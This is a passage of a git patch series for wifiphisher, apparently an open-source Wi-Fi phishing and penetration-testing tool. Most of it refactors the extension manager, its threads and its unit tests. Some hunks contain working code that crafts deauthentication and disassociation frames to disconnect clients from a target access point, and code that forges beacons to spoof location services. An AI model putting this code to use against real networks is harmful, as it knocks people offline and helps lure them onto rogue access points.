+             os.remove('/tmp/wifiphisher-webserver.tmp')
+@@ -792,7 +791,8 @@ def start(self):
+                 'APs': APs_context, 
+                 'args': args
+             }
+-            self.em = extensions.ExtensionManager(mon_iface.get_name(), shared_data)
++            self.em.set_interface(mon_iface.get_name())
++            self.em.init_extensions(shared_data)
+             self.em.start_extensions()
+ 
+         # Main loop.
+
+From cf12ba7153770cae2a1a1641c4ea784693d2b8ae Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Tue, 9 May 2017 07:12:58 -0400
+Subject: [PATCH 04/22] Moved module load path in constants
+
+---
+ wifiphisher/common/constants.py  | 1 +
+ wifiphisher/common/extensions.py | 2 +-
+ 2 files changed, 2 insertions(+), 1 deletion(-)
+
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index d7ec5715..d073c31a 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -10,6 +10,7 @@
+ 
+ # Basic configuration
+ EXTENSIONS = ["deauth", "lure10"]
++EXTENSIONS_LOADPATH = "wifiphisher.extensions."
+ PORT = 8080
+ SSL_PORT = 443
+ CHANNEL = 6
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 24fa6031..9aab2009 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -84,7 +84,7 @@ def init_extensions(self, shared_data):
+                       shared_data.keys())(**shared_data)
+         # Initialize all extensions with the shared data
+         for m in constants.EXTENSIONS:
+-            mod = importlib.import_module("wifiphisher.extensions." + m)
++            mod = importlib.import_module(constants.EXTENSIONS_LOADPATH + m)
+             Class = getattr(mod, m.title())
+             obj = Class(shared_data)
+             self._extensions.append(obj)
+
+From c337d8dd9b48ac6d0c15ff15e0f6cb7ef3cb464f Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Tue, 9 May 2017 13:00:05 -0400
+Subject: [PATCH 05/22] Fixed doc.
+
+---
+ wifiphisher/common/extensions.py | 4 ++--
+ 1 file changed, 2 insertions(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 9aab2009..0810d059 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -144,8 +144,8 @@ def get_output(self):
+ 
+     def _process_packet(self, pkt):
+         """
+-        Gets the output of each extension.
+-        Merges the outputs in a list and returns it.
++        Pass each captured packet to each module.
++        Gets the packets to send.
+ 
+         :param self: An ExtensionManager object
+         :type self: ExtensionManager
+
+From c64ba6c9c59da26ed41a293287923469eaeea785 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Tue, 9 May 2017 13:02:13 -0400
+Subject: [PATCH 06/22] Unit-testing for Extension Manager
+
+---
+ tests/__init__.py        |   0
+ tests/test_extensions.py | 119 +++++++++++++++++++++++++++++++++++++++
+ 2 files changed, 119 insertions(+)
+ create mode 100644 tests/__init__.py
+ create mode 100644 tests/test_extensions.py
+
+diff --git a/tests/__init__.py b/tests/__init__.py
+new file mode 100644
+index 00000000..e69de29b
+diff --git a/tests/test_extensions.py b/tests/test_extensions.py
+new file mode 100644
+index 00000000..8a095a17
+--- /dev/null
++++ b/tests/test_extensions.py
+@@ -0,0 +1,119 @@
++import sys
++import os
++import unittest
++import mock
++import shutil
++
++dir_of_executable = os.path.dirname(__file__)
++path_to_project_root = os.path.abspath(os.path.join(dir_of_executable, '..'))
++sys.path.insert(0, path_to_project_root)
++os.chdir(path_to_project_root)
++
++import wifiphisher.common.extensions as extensions
++import wifiphisher.common.constants as constants
++import scapy.layers.dot11 as dot11
++
++CONTENTS_EXTENSION_1 = """
++import os
++import importlib
++import struct
++
++class Extension1(object):
++
++    def __init__(self, shared_data):
++        self.data = shared_data
++
++    def get_packet(self, pkt):
++        return [self.data.one]
++
++    def send_output(self):
++        return ["one", "two"]
++
++    def on_exit(self):
++        pass
++"""
++
++CONTENTS_EXTENSION_2 = """
++import os
++import importlib
++import struct
++
++class Extension2(object):
++
++    def __init__(self, shared_data):
++        self.vars = [2, 3, 4]
++
++    def get_packet(self, pkt):
++        return self.vars
++
++    def send_output(self):
++        return ["three", "four", "five"]
++
++    def on_exit(self):
++        pass
++"""
++
++class TestExtensionManager(unittest.TestCase):
++
++    def setUp(self):
++        os.mkdir("tests/extensions")
++        with open("tests/extensions/__init__.py", "a") as f:
++            os.utime("tests/extensions/__init__.py", None)
++            f.close()
++        with open("tests/extensions/extension1.py", "w") as f:
++            f.write(CONTENTS_EXTENSION_1)
++            f.close()
++        with open("tests/extensions/extension2.py", "w") as f:
++            f.write(CONTENTS_EXTENSION_2)
++            f.close()
++
++    @mock.patch("wifiphisher.common.constants.EXTENSIONS", ["extension1"])    
++    @mock.patch("wifiphisher.common.constants.EXTENSIONS_LOADPATH", "tests.extensions.")
++    @mock.patch("wifiphisher.common.extensions.ExtensionManager._send", return_value=0)
++    def test_single_extension(self, send_func):
++        # Init an EM and pass some shared data
++        self.em = extensions.ExtensionManager()
++        shared_data = {"one": 1, "two": 2}
++        self.em.init_extensions(shared_data)
++        assert not send_func.called
++        self.em.start_extensions()
++        # A deauth packet appears in the air
++        packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
++                addr1="00:00:00:00:00:00", addr2="00:00:00:00:00:00", addr3="00:00:00:00:00:00") \
++              / dot11.Dot11Deauth())
++        self.em._process_packet(packet)
++        # After EM starts, the send daemon is triggered and
++        # sends any packets from extensions
++        assert send_func.called == 1
++        # The extension1.py sent packet "1" and returned output
++        # "one", "two". Validate with get_packet(), send_output()
++        assert self.em._packets_to_send == [1] 
++        assert self.em.get_output() == ["one", "two"]
++
++    @mock.patch("wifiphisher.common.constants.EXTENSIONS", ["extension1", "extension2"])    
++    @mock.patch("wifiphisher.common.constants.EXTENSIONS_LOADPATH", "tests.extensions.")
++    @mock.patch("wifiphisher.common.extensions.ExtensionManager._send", return_value=0)
++    def test_multiple_extensions(self, send_func):
++        # Init an EM and pass some shared data
++        self.em = extensions.ExtensionManager()
++        shared_data = {"one": 1, "two": 2}
++        self.em.init_extensions(shared_data)
++        self.em.start_extensions()
++        # A deauth packet appears in the air
++        packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
++                addr1="00:00:00:00:00:00", addr2="00:00:00:00:00:00", addr3="00:00:00:00:00:00") \
++              / dot11.Dot11Deauth())
++        self.em._process_packet(packet)
++        # Packets to send have been merged from the two extensions
++        # Validate with get_packet()
++        assert self.em._packets_to_send == [1, 2, 3, 4]
++        # Output has also been merged in one list.
++        # Validate with send_output()
++        assert self.em.get_output() == ["one", "two", "three", "four", "five"] 
++ 
++    def tearDown(self):
++        self.em.on_exit()
++        shutil.rmtree("tests/extensions")
++
++if __name__ == "__main__":
++    unittest.main()
+
+From bec3e56dafb6841dc7cb46de8012475c9ec69c6e Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Wed, 10 May 2017 04:36:15 -0400
+Subject: [PATCH 07/22] PEP8 fixes.
+
+---
+ wifiphisher/common/extensions.py | 56 ++++++++++++++++----------------
+ 1 file changed, 28 insertions(+), 28 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 0810d059..598249ba 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -1,15 +1,19 @@
+-import os
++"""
++All logic regarding extensions management
++"""
++
+ import importlib
+-import constants
+ import threading
+ import collections
+ import scapy.layers.dot11 as dot11
+ import scapy.arch.linux as linux
++import wifiphisher.common.constants as constants
++
+ 
+-class ExtensionManager():
++class ExtensionManager(object):
+     """
+-    Extension Manager (EM) defines an API for modular 
+-    architecture in Wifiphisher. 
++    Extension Manager (EM) defines an API for modular
++    architecture in Wifiphisher.
+ 
+     All extensions that lie under "extensions" directory
+     and are also defined in EXTENSIONS constant are loaded
+@@ -19,7 +23,7 @@ class ExtensionManager():
+ 
+     Each extension needs to be defined as a class that has
+     the name of the filename in camelcase. For example,
+-    deauth.py would have a Deauth() class. Currently, 
++    deauth.py would have a Deauth() class. Currently,
+     extensions need to provide the following methods:
+ 
+     * __init__(self, data): Basic initialization that
+@@ -27,7 +31,7 @@ class ExtensionManager():
+ 
+     * get_packet(self, pkt): Method to process individually
+       each packet captured from the second card (monitor
+-      mode). 
++      mode).
+ 
+     * send_output(self): Method that returns in a list
+       of strings the entry logs that need to be output.
+@@ -35,14 +39,10 @@ class ExtensionManager():
+ 
+     def __init__(self):
+         """
+-        Init the EM object. 
++        Init the EM object.
+ 
+         :param self: An ExtensionManager object
+         :type self: ExtensionManager
+-        :param interface: String interface object
+-        :type interface: String
+-        :param shared_data: Dictionary object
+-        :type shared_data: Dictionary
+         :return: None
+         :rtype: None
+         """
+@@ -51,7 +51,7 @@ def __init__(self):
+         self._interface = None
+         self._socket = None
+         self._should_continue = True
+-        self._packets_to_send = [] 
++        self._packets_to_send = []
+ 
+     def set_interface(self, interface):
+         """
+@@ -68,11 +68,11 @@ def set_interface(self, interface):
+ 
+     def init_extensions(self, shared_data):
+         """
+-        Init EM extensions. Should be run 
++        Init EM extensions. Should be run
+         when all shared data has been gathered.
+ 
+         :param self: An ExtensionManager object
+-        :type self: ExtensionManager 
++        :type self: ExtensionManager
+         :param shared_data: Dictionary object
+         :type shared_data: Dictionary
+         :return: None
+@@ -80,20 +80,20 @@ def init_extensions(self, shared_data):
+         """
+ 
+         # Convert shared_data from dict to named tuple
+-        shared_data = collections.namedtuple('GenericDict', \
+-                      shared_data.keys())(**shared_data)
++        shared_data = collections.namedtuple('GenericDict',
++                                             shared_data.keys())(**shared_data)
+         # Initialize all extensions with the shared data
+-        for m in constants.EXTENSIONS:
+-            mod = importlib.import_module(constants.EXTENSIONS_LOADPATH + m)
+-            Class = getattr(mod, m.title())
+-            obj = Class(shared_data)
++        for extension in constants.EXTENSIONS:
++            mod = importlib.import_module(constants.EXTENSIONS_LOADPATH + extension)
++            ExtensionClass = getattr(mod, extension.title())
++            obj = ExtensionClass(shared_data)
+             self._extensions.append(obj)
+ 
+     def start_extensions(self):
+         """
+         Starts the two main daemons of EM:
+ 
+-        1) Daemon that listens to every packet and 
++        1) Daemon that listens to every packet and
+         forwards it to each extension for further processing.
+         2) Daemon that receives special-crafted packets
+         from extensions and broadcasts them in the air.
+@@ -136,8 +136,8 @@ def get_output(self):
+         """
+ 
+         output = []
+-        for m in self._extensions:
+-            m_output = m.send_output()
++        for extension in self._extensions:
++            m_output = extension.send_output()
+             if m_output and len(m_output) > 0:
+                 output += m_output
+         return output
+@@ -155,8 +155,8 @@ def _process_packet(self, pkt):
+         :rtype: None
+         """
+ 
+-        for m in self._extensions:
+-            received_packets = m.get_packet(pkt)
++        for extension in self._extensions:
++            received_packets = extension.get_packet(pkt)
+             if received_packets and len(received_packets) > 0:
+                 self._packets_to_send += received_packets
+ 
+@@ -166,7 +166,7 @@ def _listen(self):
+         to _process_packet.
+ 
+         :param self: An ExtensionManager object
+-        :type self: ExtensionManager 
++        :type self: ExtensionManager
+         :return: None
+         :rtype: None
+         """
+@@ -182,7 +182,7 @@ def _send(self):
+         crafted by extensions.
+ 
+         :param self: An ExtensionManager object
+-        :type self: ExtensionManager 
++        :type self: ExtensionManager
+         :return: None
+         :rtype: None
+         """
+
+From 52c9d1f8ff27bf97f3ab415d75fd9fabeaee028a Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Wed, 10 May 2017 04:52:43 -0400
+Subject: [PATCH 08/22] PEP8 fixes on extensions.
+
+---
+ wifiphisher/extensions/deauth.py | 45 +++++++++++++++++++++-----------
+ wifiphisher/extensions/lure10.py | 44 ++++++++++++++++---------------
+ 2 files changed, 53 insertions(+), 36 deletions(-)
+
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index bd4a176b..36c3343a 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -5,10 +5,7 @@
+  1 to the broadcast address
+ """
+ 
+-import threading
+-import struct
+ import scapy.layers.dot11 as dot11
+-import scapy.arch.linux as linux
+ import wifiphisher.common.constants as constants
+ 
+ 
+@@ -36,7 +33,9 @@ def __init__(self, data):
+         self._data = data
+ 
+         # Craft and add deauth/disas packet to broadcast address
+-        self._craft_packet(self._data.target_ap_bssid, constants.WIFI_BROADCAST)
++        self._craft_packet(
++            self._data.target_ap_bssid,
++            constants.WIFI_BROADCAST)
+ 
+     def _craft_packet(self, sender, receiver):
+         """
+@@ -53,13 +52,25 @@ def _craft_packet(self, sender, receiver):
+         :rtype: None
+         """
+ 
+-        deauth_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
+-                    addr1=receiver, addr2=sender, addr3=self._data.target_ap_bssid) \
+-                  / dot11.Dot11Deauth())
+-
+-        disassoc_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=10, \
+-                    addr1=receiver, addr2=sender, addr3=self._data.target_ap_bssid) \
+-                  / dot11.Dot11Disas())  
++        deauth_packet = (
++            dot11.RadioTap() /
++            dot11.Dot11(
++                type=0,
++                subtype=12,
++                addr1=receiver,
++                addr2=sender,
++                addr3=self._data.target_ap_bssid) /
++            dot11.Dot11Deauth())
++
++        disassoc_packet = (
++            dot11.RadioTap() /
++            dot11.Dot11(
++                type=0,
++                subtype=10,
++                addr1=receiver,
++                addr2=sender,
++                addr3=self._data.target_ap_bssid) /
++            dot11.Dot11Disas())
+ 
+         return [disassoc_packet, deauth_packet]
+ 
+@@ -99,8 +110,10 @@ def get_packet(self, packet):
+                     self._observed_clients.append(sender)
+ 
+                     # create and add deauthentication packets for client
+-                    deauth_pkts += self._craft_packet(sender, self._data.target_ap_bssid)
+-                    deauth_pkts += self._craft_packet(self._data.target_ap_bssid, sender)
++                    deauth_pkts += self._craft_packet(sender,
++                                                      self._data.target_ap_bssid)
++                    deauth_pkts += self._craft_packet(
++                        self._data.target_ap_bssid, sender)
+ 
+                 # in case the sender is the access point
+                 elif sender == self._data.target_ap_bssid:
+@@ -108,8 +121,10 @@ def get_packet(self, packet):
+                     self._observed_clients.append(receiver)
+ 
+                     # create and add deauthentication packets for client
+-                    deauth_pkts += self._craft_packet(receiver, self._data.target_ap_bssid)
+-                    deauth_pkts += self._craft_packet(self._data.target_ap_bssid, receiver)
++                    deauth_pkts += self._craft_packet(
++                        receiver, self._data.target_ap_bssid)
++                    deauth_pkts += self._craft_packet(
++                        self._data.target_ap_bssid, receiver)
+ 
+         return deauth_pkts
+ 
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 3f635bf2..7f2963c0 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -6,13 +6,10 @@
+ Location Service
+ """
+ 
+-import os
+-import importlib
+ import struct
+-import threading
+ import wifiphisher.common.constants as constants
+ import scapy.layers.dot11 as dot11
+-import scapy.arch.linux as linux
++
+ 
+ class Lure10(object):
+     """
+@@ -45,7 +42,7 @@ def get_packet(self, pkt):
+         :type self: Lure10
+         :type packet: scapy.layers.RadioTap
+         :return: list with the crafted beacon frames
+-        :rtype: list 
++        :rtype: list
+         """
+ 
+         beacons = []
+@@ -53,21 +50,26 @@ def get_packet(self, pkt):
+         if self.first:
+             if self.data.args.lure10_exploit:
+                 area_file = constants.LOCS_DIR + self.data.args.lure10_exploit
+-                with open(area_file) as f:
+-                    wlans = [x.strip() for x in f.readlines()]
+-                    for w in wlans:
+-                        bssid, essid = w.split(' ', 1)
++                with open(area_file) as a_file:
++                    wlans = [x.strip() for x in a_file.readlines()]
++                    for wlan in wlans:
++                        bssid, essid = wlan.split(' ', 1)
+                         # Frequency for channel 7
+-                        frequency = struct.pack("<h", 2407 + 7*5)
++                        frequency = struct.pack("<h", 2407 + 7 * 5)
+                         ap_rates = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
+-                        frame =  dot11.RadioTap(len=18, present='Flags+Rate+Channel+dBm_AntSignal+Antenna', \
+-                                         notdecoded='\x00\x6c' + frequency + \
+-                                         '\xc0\x00\xc0\x01\x00\x00') \
+-                        / dot11.Dot11(subtype=8, addr1='ff:ff:ff:ff:ff:ff', addr2=bssid, addr3=bssid) \
+-                        / dot11.Dot11Beacon(cap=0x2105) \
+-                        / dot11.Dot11Elt(ID='SSID', info="") \
+-                        / dot11.Dot11Elt(ID='Rates', info=ap_rates) \
+-                        / dot11.Dot11Elt(ID='DSset', info=chr(7))
++                        frame = dot11.RadioTap(len=18, \
++                                   present='Flags+Rate+Channel+dBm_AntSignal+Antenna', \
++                                   notdecoded='\x00\x6c' + frequency + \
++                                   '\xc0\x00\xc0\x01\x00\x00') \
++                                   / dot11.Dot11(subtype=8, \
++                                       addr1='ff:ff:ff:ff:ff:ff', \
++                                       addr2=bssid, \
++                                       addr3=bssid) \
++                                   / dot11.Dot11Beacon(cap=0x2105) \
++                                   / dot11.Dot11Elt(ID='SSID', info="") \
++                                   / dot11.Dot11Elt(ID='Rates', info=ap_rates) \
++                                   / dot11.Dot11Elt(ID='DSset', \
++                                   info=chr(7))
+                         beacons.append(frame)
+ 
+             self.beacons_num = len(beacons)
+@@ -86,9 +88,9 @@ def send_output(self):
+         """
+ 
+         if self.data.args.lure10_exploit and self.first_output:
+-            return ["Lure10 - Sending " + \
+-                    str(self.beacons_num) + \
+-                   " beacons to spoof location service"]
++            return ["Lure10 - Sending " +
++                    str(self.beacons_num) +
++                    " beacons to spoof location service"]
+             self.first_output = False
+ 
+     def on_exit(self):
+
+From 445fbeb935587589b8b3ceaabc2eed8e56439582 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Wed, 10 May 2017 06:16:44 -0400
+Subject: [PATCH 09/22] Removed on_exit() for extensions.
+
+---
+ wifiphisher/extensions/deauth.py | 11 -----------
+ wifiphisher/extensions/lure10.py | 11 -----------
+ 2 files changed, 22 deletions(-)
+
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index 36c3343a..d97d43c7 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -139,14 +139,3 @@ def send_output(self):
+         """
+ 
+         return ["DEAUTH/DISAS - " + c for c in self._observed_clients]
+-
+-    def on_exit(self):
+-        """
+-        Stop deauthing on exit.
+-
+-        :param self: A Deauthentication object
+-        :return: None
+-        :rtype: None
+-        """
+-
+-        self._should_continue = False
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 7f2963c0..5835bed9 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -92,14 +92,3 @@ def send_output(self):
+                     str(self.beacons_num) +
+                     " beacons to spoof location service"]
+             self.first_output = False
+-
+-    def on_exit(self):
+-        """
+-        Do nothing on exit.
+-
+-        :param self: A Lure10 object
+-        :return: None
+-        :rtype: None
+-        """
+-
+-        pass
+
+From 045dc285cf80cc1ea1adb565ce3370f7c36c6299 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Wed, 10 May 2017 06:18:09 -0400
+Subject: [PATCH 10/22] Shutdown threads in a smoother way.
+
+---
+ wifiphisher/common/extensions.py | 56 ++++++++++++++++++++++++--------
+ 1 file changed, 42 insertions(+), 14 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 598249ba..3a69f50b 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -52,6 +52,8 @@ def __init__(self):
+         self._socket = None
+         self._should_continue = True
+         self._packets_to_send = []
++        self.listen_thread = threading.Thread(target=self._listen)
++        self.send_thread = threading.Thread(target=self._send)
+ 
+     def set_interface(self, interface):
+         """
+@@ -105,12 +107,9 @@ def start_extensions(self):
+         """
+ 
+         # One daemon is listening for packets...
+-        listen_thread = threading.Thread(target=self._listen)
+-        listen_thread.start()
++        self.listen_thread.start()
+         # ...another daemon is sending packets
+-        send_thread = threading.Thread(
+-            target=self._send)
+-        send_thread.start()
++        self.send_thread.start()
+ 
+     def on_exit(self):
+         """
+@@ -123,6 +122,8 @@ def on_exit(self):
+         """
+ 
+         self._should_continue = False
++        self.listen_thread.join(5)
++        self.send_thread.join(5) 
+ 
+     def get_output(self):
+         """
+@@ -160,6 +161,20 @@ def _process_packet(self, pkt):
+             if received_packets and len(received_packets) > 0:
+                 self._packets_to_send += received_packets
+ 
++    def _stopfilter(self, pkt):
++        """
++        A scapy filter to determine if we need to stop.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :param self: A Scapy packet object
++        :type self: Scapy Packet
++        :return: True or False
++        :rtype: Boolean
++        """
++
++        return not self._should_continue
++
+     def _listen(self):
+         """
+         Listening thread. Listens for packets and forwards them
+@@ -171,10 +186,15 @@ def _listen(self):
+         :rtype: None
+         """
+ 
+-        # continue to find clients until told otherwise
+-        while self._should_continue:
+-            dot11.sniff(iface=self._interface, prn=self._process_packet,
+-                        count=1, store=0)
++        try:
++            while self._should_continue:
++                # continue to find clients until told otherwise
++                dot11.sniff(iface=self._interface, prn=self._process_packet,
++                            count=1, store=0, stop_filter=self._stopfilter)
++        # Don't display "Network is down" if shutting down
++        except:
++            if not self._should_continue:
++                pass
+ 
+     def _send(self):
+         """
+@@ -187,8 +207,16 @@ def _send(self):
+         :rtype: None
+         """
+ 
+-        while self._should_continue:
+-            if len(self._packets_to_send) > 0:
+-                while self._should_continue:
+-                    for pkt in self._packets_to_send:
+-                        self._socket.send(pkt)
++        try:
++            while self._should_continue:
++                if len(self._packets_to_send) > 0:
++                    while self._should_continue:
++                        for pkt in self._packets_to_send:
++                            self._socket.send(pkt)
++            time.sleep(1)
++            # Close socket
++            self._socket.close()
++        # Don't display "Network is down" if shutting down
++        except:
++            if not self._should_continue:
++                pass
+
+From b32a82c8e4643da3030d998fc04e25428ba1bd4f Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Fri, 12 May 2017 04:39:14 -0400
+Subject: [PATCH 11/22] Join the threads only if they are running.
+
+---
+ wifiphisher/common/extensions.py | 6 ++++--
+ 1 file changed, 4 insertions(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 3a69f50b..01b09171 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -122,8 +122,10 @@ def on_exit(self):
+         """
+ 
+         self._should_continue = False
+-        self.listen_thread.join(5)
+-        self.send_thread.join(5) 
++        if self.listen_thread.is_alive():
++            self.listen_thread.join(5)
++        if self.send_thread.is_alive():
++            self.send_thread.join(5) 
+ 
+     def get_output(self):
+         """
+
+From 578b11ae2b27c9e8789c360cd8f74dfd2a558a2d Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Fri, 12 May 2017 06:12:50 -0400
+Subject: [PATCH 12/22] Updated tests, pep8 fixes.
+
+---
+ tests/test_extensions.py | 88 ++++++++++++++++++++++------------------
+ 1 file changed, 49 insertions(+), 39 deletions(-)
+
+diff --git a/tests/test_extensions.py b/tests/test_extensions.py
+index 8a095a17..d561dcb7 100644
+--- a/tests/test_extensions.py
++++ b/tests/test_extensions.py
+@@ -1,3 +1,7 @@
++"""
++Unit tests for Extension Manager
++"""
++
+ import sys
+ import os
+ import unittest
+@@ -28,9 +32,6 @@ def get_packet(self, pkt):
+ 
+     def send_output(self):
+         return ["one", "two"]
+-
+-    def on_exit(self):
+-        pass
+ """
+ 
+ CONTENTS_EXTENSION_2 = """
+@@ -48,11 +49,9 @@ def get_packet(self, pkt):
+ 
+     def send_output(self):
+         return ["three", "four", "five"]
+-
+-    def on_exit(self):
+-        pass
+ """
+ 
++
+ class TestExtensionManager(unittest.TestCase):
+ 
+     def setUp(self):
+@@ -67,53 +66,64 @@ def setUp(self):
+             f.write(CONTENTS_EXTENSION_2)
+             f.close()
+ 
+-    @mock.patch("wifiphisher.common.constants.EXTENSIONS", ["extension1"])    
+-    @mock.patch("wifiphisher.common.constants.EXTENSIONS_LOADPATH", "tests.extensions.")
+-    @mock.patch("wifiphisher.common.extensions.ExtensionManager._send", return_value=0)
+-    def test_single_extension(self, send_func):
++    @mock.patch("wifiphisher.common.constants.EXTENSIONS", ["extension1"])
++    @mock.patch(
++        "wifiphisher.common.constants.EXTENSIONS_LOADPATH",
++        "tests.extensions.")
++    def test_single_extension(self):
+         # Init an EM and pass some shared data
+-        self.em = extensions.ExtensionManager()
++        em = extensions.ExtensionManager()
++        em.set_interface("wlan0")
+         shared_data = {"one": 1, "two": 2}
+-        self.em.init_extensions(shared_data)
+-        assert not send_func.called
+-        self.em.start_extensions()
++        em.init_extensions(shared_data)
+         # A deauth packet appears in the air
+-        packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
+-                addr1="00:00:00:00:00:00", addr2="00:00:00:00:00:00", addr3="00:00:00:00:00:00") \
+-              / dot11.Dot11Deauth())
+-        self.em._process_packet(packet)
+-        # After EM starts, the send daemon is triggered and
+-        # sends any packets from extensions
+-        assert send_func.called == 1
++        packet = (
++            dot11.RadioTap() /
++            dot11.Dot11(
++                type=0,
++                subtype=12,
++                addr1="00:00:00:00:00:00",
++                addr2="00:00:00:00:00:00",
++                addr3="00:00:00:00:00:00") /
++            dot11.Dot11Deauth())
++        em._process_packet(packet)
+         # The extension1.py sent packet "1" and returned output
+         # "one", "two". Validate with get_packet(), send_output()
+-        assert self.em._packets_to_send == [1] 
+-        assert self.em.get_output() == ["one", "two"]
+-
+-    @mock.patch("wifiphisher.common.constants.EXTENSIONS", ["extension1", "extension2"])    
+-    @mock.patch("wifiphisher.common.constants.EXTENSIONS_LOADPATH", "tests.extensions.")
+-    @mock.patch("wifiphisher.common.extensions.ExtensionManager._send", return_value=0)
+-    def test_multiple_extensions(self, send_func):
++        assert em._packets_to_send == [1]
++        assert em.get_output() == ["one", "two"]
++
++    @mock.patch(
++        "wifiphisher.common.constants.EXTENSIONS", [
++            "extension1", "extension2"])
++    @mock.patch(
++        "wifiphisher.common.constants.EXTENSIONS_LOADPATH",
++        "tests.extensions.")
++    def test_multiple_extensions(self):
+         # Init an EM and pass some shared data
+-        self.em = extensions.ExtensionManager()
++        em = extensions.ExtensionManager()
+         shared_data = {"one": 1, "two": 2}
+-        self.em.init_extensions(shared_data)
+-        self.em.start_extensions()
++        em.init_extensions(shared_data)
+         # A deauth packet appears in the air
+-        packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
+-                addr1="00:00:00:00:00:00", addr2="00:00:00:00:00:00", addr3="00:00:00:00:00:00") \
+-              / dot11.Dot11Deauth())
+-        self.em._process_packet(packet)
++        packet = (
++            dot11.RadioTap() /
++            dot11.Dot11(
++                type=0,
++                subtype=12,
++                addr1="00:00:00:00:00:00",
++                addr2="00:00:00:00:00:00",
++                addr3="00:00:00:00:00:00") /
++            dot11.Dot11Deauth())
++        em._process_packet(packet)
+         # Packets to send have been merged from the two extensions
+         # Validate with get_packet()
+-        assert self.em._packets_to_send == [1, 2, 3, 4]
++        assert em._packets_to_send == [1, 2, 3, 4]
+         # Output has also been merged in one list.
+         # Validate with send_output()
+-        assert self.em.get_output() == ["one", "two", "three", "four", "five"] 
+- 
++        assert em.get_output() == ["one", "two", "three", "four", "five"]
++
+     def tearDown(self):
+-        self.em.on_exit()
+         shutil.rmtree("tests/extensions")
+ 
++
+ if __name__ == "__main__":
+     unittest.main()
+
+From 08a3ea2033f2219c080e4c5a0a4a6fdb273b4315 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Sat, 13 May 2017 08:04:32 -0400
+Subject: [PATCH 13/22] Added channel hopping capabilities for extension
+ manager.
+
+---
+ tests/test_extensions.py         | 12 +++--
+ wifiphisher/common/extensions.py | 83 +++++++++++++++++++++++++-------
+ wifiphisher/extensions/deauth.py | 26 +++++++---
+ wifiphisher/extensions/lure10.py | 36 ++++++++------
+ wifiphisher/pywifiphisher.py     |  2 +-
+ 5 files changed, 115 insertions(+), 44 deletions(-)
+
+diff --git a/tests/test_extensions.py b/tests/test_extensions.py
+index d561dcb7..2e573e40 100644
+--- a/tests/test_extensions.py
++++ b/tests/test_extensions.py
+@@ -13,6 +13,7 @@
+ sys.path.insert(0, path_to_project_root)
+ os.chdir(path_to_project_root)
+ 
++import wifiphisher.common.interfaces as interfaces
+ import wifiphisher.common.extensions as extensions
+ import wifiphisher.common.constants as constants
+ import scapy.layers.dot11 as dot11
+@@ -28,7 +29,7 @@ def __init__(self, shared_data):
+         self.data = shared_data
+ 
+     def get_packet(self, pkt):
+-        return [self.data.one]
++        return (["1"], [self.data.one])
+ 
+     def send_output(self):
+         return ["one", "two"]
+@@ -45,7 +46,7 @@ def __init__(self, shared_data):
+         self.vars = [2, 3, 4]
+ 
+     def get_packet(self, pkt):
+-        return self.vars
++        return (["1"], self.vars)
+ 
+     def send_output(self):
+         return ["three", "four", "five"]
+@@ -73,7 +74,7 @@ def setUp(self):
+     def test_single_extension(self):
+         # Init an EM and pass some shared data
+         em = extensions.ExtensionManager()
+-        em.set_interface("wlan0")
++        em.set_interface(interfaces.NetworkAdapter("wlan0"))
+         shared_data = {"one": 1, "two": 2}
+         em.init_extensions(shared_data)
+         # A deauth packet appears in the air
+@@ -89,7 +90,8 @@ def test_single_extension(self):
+         em._process_packet(packet)
+         # The extension1.py sent packet "1" and returned output
